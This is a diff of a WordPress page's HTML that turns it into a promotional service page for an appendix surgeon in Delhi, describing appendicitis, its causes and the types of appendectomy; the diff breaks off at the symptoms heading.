+<body itemtype='https://schema.org/WebPage' itemscope='itemscope' class="wp-singular page-template-default page page-id-1665 page-child parent-pageid-310 wp-custom-logo wp-embed-responsive wp-theme-astra ast-desktop ast-page-builder-template ast-no-sidebar astra-4.13.1 ast-single-post ast-inherit-site-logo-transparent ast-theme-transparent-header ast-hfb-header elementor-default elementor-kit-307 elementor-page elementor-page-1665">
 			<script>
 			(function(){var w=document.documentElement.clientWidth;if(w>0&&w<=921){document.body.classList.add('ast-header-break-point');document.body.classList.remove('ast-desktop');}})();
 			</script>
@@ -483,7 +509,7 @@ class="hfeed site" id="page">
 			<div class="ast-main-header-bar-alignment"><div class="main-header-bar-navigation"><nav class="site-navigation ast-flex-grow-1 navigation-accessibility site-header-focus-item" id="primary-site-navigation-desktop" aria-label="Primary Site Navigation" itemtype="https://schema.org/SiteNavigationElement" itemscope="itemscope"><div class="main-navigation ast-inline-flex"><ul id="ast-hf-menu-1" class="main-header-menu ast-menu-shadow ast-nav-menu ast-flex  submenu-with-border stack-on-mobile"><li id="menu-item-317" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-home menu-item-317"><a href="/" class="menu-link">Home</a></li>
 <li id="menu-item-1726" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1726"><a href="/about/" class="menu-link">About</a></li>
 <li id="menu-item-1737" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1737"><a href="/blog/" class="menu-link">Blog</a></li>
-<li id="menu-item-2173" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-has-children menu-item-2173"><a aria-expanded="false" href="/services/" class="menu-link">Services<span role="button" class="dropdown-menu-toggle ast-header-navigation-arrow" tabindex="0" aria-expanded="false" aria-label="Menu Toggle" aria-haspopup="true"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
+<li id="menu-item-2173" class="menu-item menu-item-type-post_type menu-item-object-page current-page-ancestor current-menu-ancestor current-menu-parent current-page-parent current_page_parent current_page_ancestor menu-item-has-children menu-item-2173"><a aria-expanded="false" href="/services/" class="menu-link">Services<span role="button" class="dropdown-menu-toggle ast-header-navigation-arrow" tabindex="0" aria-expanded="false" aria-label="Menu Toggle" aria-haspopup="true"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
                 </svg></span></span></a><button class="ast-menu-toggle" aria-expanded="false" aria-label="Toggle Menu"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
@@ -495,7 +521,7 @@ class="hfeed site" id="page">
 	<li id="menu-item-1719" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1719"><a href="/services/thyroid-surgeon-in-delhi/" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
                 </svg></span>Thyroid Surgery</a></li>
-	<li id="menu-item-1720" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1720"><a href="/services/appendix-surgeon-in-delhi/" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
+	<li id="menu-item-1720" class="menu-item menu-item-type-post_type menu-item-object-page current-menu-item page_item page-item-1665 current_page_item menu-item-1720"><a href="/services/appendix-surgeon-in-delhi/" aria-current="page" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
                 </svg></span>Appendix Surgery</a></li>
 	<li id="menu-item-1721" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1721"><a href="/services/colorectal-surgeon-in-delhi/" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
@@ -561,7 +587,7 @@ class="hfeed site" id="page">
 			<div class="ast-main-header-bar-alignment"><div class="main-header-bar-navigation"><nav class="site-navigation ast-flex-grow-1 navigation-accessibility site-header-focus-item" id="ast-mobile-site-navigation" aria-label="Site Navigation: Main Menu" itemtype="https://schema.org/SiteNavigationElement" itemscope="itemscope"><div class="main-navigation"><ul id="ast-hf-mobile-menu" class="main-header-menu ast-nav-menu ast-flex  submenu-with-border astra-menu-animation-fade  stack-on-mobile"><li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-home menu-item-317"><a href="/" class="menu-link">Home</a></li>
 <li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1726"><a href="/about/" class="menu-link">About</a></li>
 <li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1737"><a href="/blog/" class="menu-link">Blog</a></li>
-<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-has-children menu-item-2173"><a aria-expanded="false" href="/services/" class="menu-link">Services<span role="button" class="dropdown-menu-toggle ast-header-navigation-arrow" tabindex="0" aria-expanded="false" aria-label="Menu Toggle" aria-haspopup="true"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
+<li class="menu-item menu-item-type-post_type menu-item-object-page current-page-ancestor current-menu-ancestor current-menu-parent current-page-parent current_page_parent current_page_ancestor menu-item-has-children menu-item-2173"><a aria-expanded="false" href="/services/" class="menu-link">Services<span role="button" class="dropdown-menu-toggle ast-header-navigation-arrow" tabindex="0" aria-expanded="false" aria-label="Menu Toggle" aria-haspopup="true"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
                 </svg></span></span></a><button class="ast-menu-toggle" aria-expanded="false" aria-label="Toggle Menu"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
@@ -573,7 +599,7 @@ class="hfeed site" id="page">
 	<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1719"><a href="/services/thyroid-surgeon-in-delhi/" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
                 </svg></span>Thyroid Surgery</a></li>
-	<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1720"><a href="/services/appendix-surgeon-in-delhi/" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
+	<li class="menu-item menu-item-type-post_type menu-item-object-page current-menu-item page_item page-item-1665 current_page_item menu-item-1720"><a href="/services/appendix-surgeon-in-delhi/" aria-current="page" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
                 </svg></span>Appendix Surgery</a></li>
 	<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1721"><a href="/services/colorectal-surgeon-in-delhi/" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
@@ -604,7 +630,7 @@ class="hfeed site" id="page">
 		
 					<main id="main" class="site-main">
 				<article
-class="post-309 page type-page status-publish ast-article-single" id="post-309" itemtype="https://schema.org/CreativeWork" itemscope="itemscope">
+class="post-1665 page type-page status-publish ast-article-single" id="post-1665" itemtype="https://schema.org/CreativeWork" itemscope="itemscope">
 	
 				<header class="entry-header ast-no-title ast-header-without-markup">
 							</header> <!-- .entry-header -->
@@ -613,77 +639,774 @@ class="post-309 page type-page status-publish ast-article-single" id="post-309" 
 	itemprop="text">
 
 	
-	
-
-<div class="kk-star-ratings kksr-auto kksr-align-left kksr-valign-top"
-    data-payload='{&quot;align&quot;:&quot;left&quot;,&quot;id&quot;:&quot;309&quot;,&quot;slug&quot;:&quot;default&quot;,&quot;valign&quot;:&quot;top&quot;,&quot;ignore&quot;:&quot;&quot;,&quot;reference&quot;:&quot;auto&quot;,&quot;class&quot;:&quot;&quot;,&quot;count&quot;:&quot;0&quot;,&quot;legendonly&quot;:&quot;&quot;,&quot;readonly&quot;:&quot;&quot;,&quot;score&quot;:&quot;0&quot;,&quot;starsonly&quot;:&quot;&quot;,&quot;best&quot;:&quot;5&quot;,&quot;gap&quot;:&quot;5&quot;,&quot;greet&quot;:&quot;Rate this page&quot;,&quot;legend&quot;:&quot;0\/5 - (0 votes)&quot;,&quot;size&quot;:&quot;24&quot;,&quot;title&quot;:&quot;Projects&quot;,&quot;width&quot;:&quot;0&quot;,&quot;_legend&quot;:&quot;{score}\/{best} - ({count} {votes})&quot;,&quot;font_factor&quot;:&quot;1.25&quot;}'>
-            
-<div class="kksr-stars">
-    
-<div class="kksr-stars-inactive">
-            <div class="kksr-star" data-star="1" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" data-star="2" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" data-star="3" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" data-star="4" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" data-star="5" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-    </div>
-    
-<div class="kksr-stars-active" style="width: 0px;">
-            <div class="kksr-star" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-    </div>
-</div>
-                
-
-<div class="kksr-legend" style="font-size: 19.2px;">
-            <span class="kksr-muted">Rate this page</span>
-    </div>
-    </div>
-		<div data-elementor-type="wp-page" data-elementor-id="309" class="elementor elementor-309">
+			<div data-elementor-type="wp-page" data-elementor-id="1665" class="elementor elementor-1665">
+						<section class="elementor-section elementor-top-section elementor-element elementor-element-dc7a7d5 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="dc7a7d5" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-12c842b" data-id="12c842b" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-6946ed4 elementor-widget elementor-widget-heading" data-id="6946ed4" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h1 class="elementor-heading-title elementor-size-default">Leading Appendix Surgeon in Delhi: Dr. Pawanindra Lal</h1>				</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-0052c41 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="0052c41" data-element_type="section" data-e-type="section">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-6a68e41" data-id="6a68e41" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-7352b43 elementor-widget elementor-widget-spacer" data-id="7352b43" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-spacer">
+			<div class="elementor-spacer-inner"></div>
+		</div>
 						</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-edd1f5d elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="edd1f5d" data-element_type="section" data-e-type="section">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-e71c00f" data-id="e71c00f" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-1d12962 elementor-widget elementor-widget-heading" data-id="1d12962" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">Understanding Appendix</h2>				</div>
+				</div>
+				<div class="elementor-element elementor-element-8fcf86e elementor-widget elementor-widget-text-editor" data-id="8fcf86e" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>The appendix is a small, finger-shaped pouch attached to the large intestine, located in the lower right abdomen. While its exact function in the human body remains somewhat unclear, some research suggests it may play a role in maintaining healthy gut bacteria and supporting the immune system. Despite its potential benefits, the appendix is most commonly known for the medical condition it causes when inflamed, known as appendicitis.</p><p>When the appendix becomes blocked, usually by stool, foreign bodies, or infections, it can become swollen, leading to painful conditions that require prompt medical intervention. </p>								</div>
+				</div>
+					</div>
+		</div>
+				<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-a7a5006" data-id="a7a5006" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-b4b0213 elementor-widget elementor-widget-image" data-id="b4b0213" data-element_type="widget" data-e-type="widget" data-settings="{&quot;_animation&quot;:&quot;none&quot;}" data-widget_type="image.default">
+				<div class="elementor-widget-container">
+															<img fetchpriority="high" decoding="async" width="800" height="450" src="/wp-content/uploads/2025/05/gty_240904_appendicitis_800x450.webp" class="attachment-full size-full wp-image-2006" alt="Appendix Surgery" srcset="/wp-content/uploads/2025/05/gty_240904_appendicitis_800x450.webp 800w, /wp-content/uploads/2025/05/gty_240904_appendicitis_800x450-300x169.webp 300w, /wp-content/uploads/2025/05/gty_240904_appendicitis_800x450-768x432.webp 768w" sizes="(max-width: 800px) 100vw, 800px" />															</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-ecd02d3 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="ecd02d3" data-element_type="section" data-e-type="section">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-8c00fd4" data-id="8c00fd4" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-ccdc015 elementor-widget elementor-widget-spacer" data-id="ccdc015" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-spacer">
+			<div class="elementor-spacer-inner"></div>
+		</div>
+						</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-3c36cad elementor-section-content-middle elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="3c36cad" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+						<div class="elementor-container elementor-column-gap-wide">
+					<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-abb0b61" data-id="abb0b61" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-0db0a73 elementor-widget__width-auto elementor-widget-tablet__width-initial elementor-widget elementor-widget-text-editor" data-id="0db0a73" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p><b>Get back to your health with our Leading Appendix Surgeon in Delhi. Schedule an appointment!</b></p>								</div>
+				</div>
+					</div>
+		</div>
+				<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-78e9f3b" data-id="78e9f3b" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-f6123f0 elementor-align-center elementor-widget elementor-widget-button" data-id="f6123f0" data-element_type="widget" data-e-type="widget" data-widget_type="button.default">
+				<div class="elementor-widget-container">
+									<div class="elementor-button-wrapper">
+					<a class="elementor-button elementor-button-link elementor-size-sm" href="https://wa.me/919891209609" target="_blank" rel="noopener">
+						<span class="elementor-button-content-wrapper">
+									<span class="elementor-button-text">Book Now</span>
+					</span>
+					</a>
+				</div>
+								</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-04d0a08 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="04d0a08" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-9ce45c5" data-id="9ce45c5" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-321c1b5 elementor-widget elementor-widget-spacer" data-id="321c1b5" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-spacer">
+			<div class="elementor-spacer-inner"></div>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-09c5914 elementor-widget elementor-widget-heading" data-id="09c5914" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">What is  Appendix Surgery?</h2>				</div>
+				</div>
+				<div class="elementor-element elementor-element-29ef5fa elementor-widget-divider--view-line elementor-widget elementor-widget-divider" data-id="29ef5fa" data-element_type="widget" data-e-type="widget" data-widget_type="divider.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-divider">
+			<span class="elementor-divider-separator">
+						</span>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-26a92d2 elementor-widget elementor-widget-text-editor" data-id="26a92d2" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p class="" data-start="1066" data-end="1363">Appendix surgery, or appendectomy, is the surgical removal of the appendix, typically performed to treat appendicitis. The surgery aims to remove the inflamed appendix before it bursts, preventing severe complications like peritonitis, a life-threatening infection of the abdominal cavity.</p>
+<p class="" data-start="1365" data-end="1416">Appendectomy can be done using two primary methods:</p>
+<ol data-start="1418" data-end="1954">
+<li class="" data-start="1418" data-end="1659">
+<p class="" data-start="1421" data-end="1659"><strong data-start="1421" data-end="1443">Open Appendectomy:</strong> This traditional procedure involves making a larger incision in the lower right abdomen to access and remove the appendix. This method is often preferred if the appendix has ruptured or if complications have arisen.</p>
+</li>
+<li class="" data-start="1664" data-end="1954">
+<p class="" data-start="1667" data-end="1954"><strong data-start="1667" data-end="1697">Laparoscopic Appendectomy:</strong> A minimally invasive surgery where small incisions are made, and a laparoscope (a thin tube with a camera) is used to guide the surgeon in removing the appendix. This method is less invasive, resulting in a quicker recovery, reduced pain, and minimal scarring.</p>
+</li>
+</ol>
+<p class="" data-start="1956" data-end="2120">If you&#8217;re looking for Appendix Surgery in Delhi, it&#8217;s crucial to choose a skilled surgeon who specializes in this procedure to ensure the possible outcome.</p>								</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-abe5776 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="abe5776" data-element_type="section" data-e-type="section">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-89b1663" data-id="89b1663" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap">
+							</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-b57a647 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="b57a647" data-element_type="section" data-e-type="section">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-e789d34" data-id="e789d34" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-ae7bd87 elementor-widget elementor-widget-heading" data-id="ae7bd87" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">Understanding Laparoscopic Appendectomy</h2>				</div>
+				</div>
+				<div class="elementor-element elementor-element-54ee94b elementor-widget-divider--view-line elementor-widget elementor-widget-divider" data-id="54ee94b" data-element_type="widget" data-e-type="widget" data-widget_type="divider.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-divider">
+			<span class="elementor-divider-separator">
+						</span>
+		</div>
+						</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-1016001 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="1016001" data-element_type="section" data-e-type="section">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-aac1002" data-id="aac1002" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-08b5f9a elementor-widget elementor-widget-text-editor" data-id="08b5f9a" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p data-start="303" data-end="757">A <strong data-start="305" data-end="334">laparoscopic appendectomy</strong> is a minimally invasive surgical procedure used to remove the appendix, most often performed when it becomes inflamed or infected — a condition known as appendicitis. In this technique, the surgeon makes a few small incisions in the abdomen and uses a thin tube with a camera (laparoscope) to view the appendix on a screen. Special surgical instruments are inserted through these incisions to remove the appendix safely.</p><p data-start="759" data-end="839">Compared to open surgery, a laparoscopic appendectomy offers several benefits:</p><ul data-start="840" data-end="1012"><li data-start="840" data-end="886"><p data-start="842" data-end="886"><strong data-start="842" data-end="863">Smaller incisions</strong> and minimal scarring</p></li><li data-start="887" data-end="919"><p data-start="889" data-end="919"><strong data-start="889" data-end="917">Less post-operative pain</strong></p></li><li data-start="920" data-end="974"><p data-start="922" data-end="974"><strong data-start="922" data-end="946">Faster recovery time</strong> and shorter hospital stay</p></li><li data-start="975" data-end="1012"><p data-start="977" data-end="1012"><strong data-start="977" data-end="1010">Lower risk of wound infection</strong></p></li></ul><p data-start="1014" data-end="1366">This procedure is suitable for most patients, including children and young adults, and is performed under general anesthesia. Recovery is usually quick, with most patients returning to normal activities within 1–2 weeks. At our centre, our skilled surgeons use advanced laparoscopic techniques to ensure safe, precise, and effective appendix removal.</p>								</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-0033811 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="0033811" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-ed78f68" data-id="ed78f68" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-4d00554 elementor-widget elementor-widget-spacer" data-id="4d00554" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-spacer">
+			<div class="elementor-spacer-inner"></div>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-e55dd08 elementor-widget elementor-widget-heading" data-id="e55dd08" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">Causes of Appendicitis</h2>				</div>
+				</div>
+				<div class="elementor-element elementor-element-74aaabb elementor-widget-divider--view-line elementor-widget elementor-widget-divider" data-id="74aaabb" data-element_type="widget" data-e-type="widget" data-widget_type="divider.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-divider">
+			<span class="elementor-divider-separator">
+						</span>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-e2238ae elementor-widget elementor-widget-text-editor" data-id="e2238ae" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p class="" data-start="3239" data-end="3370">Appendicitis occurs when the appendix becomes blocked, leading to inflammation. Several factors can cause this blockage, including:</p><ul data-start="3372" data-end="4082"><li class="" data-start="3372" data-end="3624"><p class="" data-start="3374" data-end="3624"><strong data-start="3374" data-end="3411">Blockage of the Appendix Opening:</strong> This is the most common cause of appendicitis. It can be caused by hardened stool, foreign bodies, or even tumors that block the opening between the appendix and the cecum (the first part of the large intestine).</p></li><li class="" data-start="3628" data-end="3753"><p class="" data-start="3630" data-end="3753"><strong data-start="3630" data-end="3645">Infections:</strong> Bacterial infections, especially in the intestines, can cause the appendix to become infected and inflamed.</p></li><li class="" data-start="3757" data-end="3938"><p class="" data-start="3759" data-end="3938"><strong data-start="3759" data-end="3790">Gastrointestinal Disorders:</strong> Conditions like Crohn’s disease or ulcerative colitis, which cause inflammation in the gastrointestinal tract, can also contribute to appendicitis.</p></li><li class="" data-start="3942" data-end="4082"><p class="" data-start="3944" data-end="4082"><strong data-start="3944" data-end="3964">Genetic Factors:</strong> Some individuals may have a genetic predisposition to appendicitis, making them more likely to develop the condition.</p></li></ul><p class="" data-start="4084" data-end="4244">The blockage can lead to the accumulation of bacteria, causing the appendix to swell, and if not treated quickly, it may burst, leading to severe complications.</p><h2 class="" data-start="4246" data-end="4287"> </h2>								</div>
+				</div>
+				<div class="elementor-element elementor-element-cd99d0b elementor-widget elementor-widget-heading" data-id="cd99d0b" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">Signs and Symptoms of Appendicitis</h2>				</div>
+				</div>
